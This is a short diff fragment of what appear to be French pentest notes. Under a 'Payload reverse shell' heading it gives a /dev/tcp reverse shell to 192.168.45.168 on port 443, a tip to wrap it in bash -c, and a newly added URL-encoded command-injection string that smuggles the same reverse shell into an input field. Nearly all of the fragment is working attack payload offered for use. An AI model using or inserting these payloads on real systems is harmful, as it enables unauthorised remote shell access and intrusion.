@@ -92,3 +92,4 @@ Use > Google Dorks
 Payload reverse shell.
 Attention le payload suivant sh -i >& /dev/tcp/192.168.45.168/443 0>&1 peut ne pas s'executer.
 Rajouter devant bash -c "payload"
+exemple = ";bash -c "sh+-i+>%26+/dev/tcp/192.168.45.168/443+0>%261" %23
